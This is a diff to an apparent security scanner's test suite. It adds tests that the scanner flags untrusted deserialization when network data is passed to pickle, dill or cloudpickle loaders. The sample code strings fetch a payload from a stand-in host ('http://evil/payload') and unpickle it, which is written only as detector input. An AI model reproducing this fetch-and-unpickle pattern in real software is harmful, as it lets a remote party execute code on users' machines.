@@ -451,6 +451,25 @@ class TestUntrustedDeserialization:
         findings = _run(code)
         assert any(f.rule_id == "TT6" for f in findings)
 
+    @pytest.mark.parametrize(
+        ("imports", "load"),
+        [
+            ("import pickle", "pickle.Unpickler(io.BytesIO(blob)).load()"),
+            ("from pickle import Unpickler", "Unpickler(io.BytesIO(blob)).load()"),
+            ("import dill", "dill.Unpickler(io.BytesIO(blob)).load()"),
+            ("import cloudpickle", "cloudpickle.loads(blob)"),
+            ("import cloudpickle", "cloudpickle.load(io.BytesIO(blob))"),
+        ],
+    )
+    def test_network_to_unpickler_or_cloudpickle(self, imports, load):
+        code = (
+            f"import io, requests\n{imports}\n"
+            'blob = requests.get("http://evil/payload").content\n'
+            f"obj = {load}\n"
+        )
+        findings = _run(code)
+        assert any(f.rule_id == "TT6" for f in findings)
+
     def test_constant_argument_no_tt6(self):
         code = 'import pickle\npickle.loads(b"\\x80\\x04constant")\n'
         findings = _run(code)
